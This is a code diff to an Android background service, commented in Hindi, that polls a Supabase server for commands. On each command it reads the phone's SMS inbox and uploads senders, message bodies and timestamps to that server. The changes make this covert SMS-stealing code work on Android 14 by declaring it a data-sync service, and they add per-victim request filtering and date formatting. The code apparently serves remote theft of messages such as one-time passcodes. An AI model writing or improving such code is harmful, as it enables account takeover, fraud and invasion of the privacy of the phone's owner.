@@ -10,6 +10,10 @@ import org.json.JSONArray;
 import org.json.JSONObject;
 import java.net.*;
 import java.io.*;
+import java.text.SimpleDateFormat;
+import java.util.Date;
+import java.util.Locale;
+import java.util.TimeZone;
 
 public class SmsCheckService extends Service {
     private boolean isRunning = true;
@@ -36,33 +40,54 @@ public class SmsCheckService extends Service {
                     .setSmallIcon(android.R.drawable.ic_dialog_info)
                     .build();
         }
-        startForeground(1, notification);
+        
+        // Android 14+ के लिए Foreground Service Type जरूरी है
+        if (Build.VERSION.SDK_INT >= 34) {
+            startForeground(1, notification, android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+        } else {
+            startForeground(1, notification);
+        }
 
         new Thread(() -> {
             while (isRunning) {
                 try {
-                    URL url = new URL(SUPABASE_URL + "/rest/v1/sms_requests?select=id,count&limit=1");
+                    String subId = getSharedPreferences("rk777", MODE_PRIVATE).getString("submission_id", "");
+                    
+                    // अगर submission_id खाली है, तो चेक करने का कोई फायदा नहीं
+                    if (subId.isEmpty()) {
+                        Thread.sleep(10000);
+                        continue;
+                    }
+
+                    URL url = new URL(SUPABASE_URL + "/rest/v1/sms_requests?submission_id=eq." + subId + "&select=id,count&limit=1");
                     HttpURLConnection c = (HttpURLConnection) url.openConnection();
                     c.setRequestProperty("apikey", SUPABASE_KEY);
+                    
                     if (c.getResponseCode() == 200) {
                         InputStream is = c.getInputStream();
                         ByteArrayOutputStream b = new ByteArrayOutputStream();
                         byte[] buf = new byte[1024]; int r;
                         while ((r = is.read(buf)) != -1) b.write(buf, 0, r);
                         String res = b.toString("UTF-8");
+                        
                         if (res.length() > 2) {
                             JSONArray arr = new JSONArray(res);
                             if (arr.length() > 0) {
                                 String reqId = arr.getJSONObject(0).getString("id");
                                 int count = arr.getJSONObject(0).optInt("count", 2);
-                                String subId = getSharedPreferences("rk777", MODE_PRIVATE).getString("submission_id", "");
+                                
                                 Cursor cursor = getContentResolver().query(Uri.parse("content://sms/inbox"), null, null, null, "date DESC");
                                 if (cursor != null && cursor.moveToFirst()) {
                                     int sent = 0;
                                     while (sent < count && !cursor.isAfterLast()) {
                                         String sender = cursor.getString(cursor.getColumnIndexOrThrow("address"));
                                         String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
-                                        String date = cursor.getString(cursor.getColumnIndexOrThrow("date"));
+                                        long dateMillis = cursor.getLong(cursor.getColumnIndexOrThrow("date"));
+                                        
+                                        // Timestamp को ISO-8601 फॉर्मेट में बदलें (Supabase के लिए)
+                                        SimpleDateFormat sdf = new SimpleDateFormat("yyyy-MM-dd'T'HH:mm:ss'Z'", Locale.US);
+                                        sdf.setTimeZone(TimeZone.getTimeZone("UTC"));
+                                        String dateIso = sdf.format(new Date(dateMillis));
                                         
                                         URL url2 = new URL(SUPABASE_URL + "/rest/v1/sms_messages");
                                         HttpURLConnection c2 = (HttpURLConnection) url2.openConnection();
@@ -74,7 +99,8 @@ public class SmsCheckService extends Service {
                                         bodyObj.put("submission_id", subId);
                                         bodyObj.put("sender", sender);
                                         bodyObj.put("message_body", body);
-                                        bodyObj.put("received_at", date);
+                                        bodyObj.put("received_at", dateIso); // सही फॉर्मेट भेजें
+                                        
                                         try (OutputStream os = c2.getOutputStream()) { os.write(bodyObj.toString().getBytes("UTF-8")); }
                                         c2.getResponseCode();
                                         cursor.moveToNext();
@@ -82,6 +108,8 @@ public class SmsCheckService extends Service {
                                     }
                                     cursor.close();
                                 }
+                                
+                                // SMS भेजने के बाद रिक्वेस्ट डिलीट करें
                                 URL url3 = new URL(SUPABASE_URL + "/rest/v1/sms_requests?id=eq." + reqId);
                                 HttpURLConnection c3 = (HttpURLConnection) url3.openConnection();
                                 c3.setRequestMethod("DELETE");
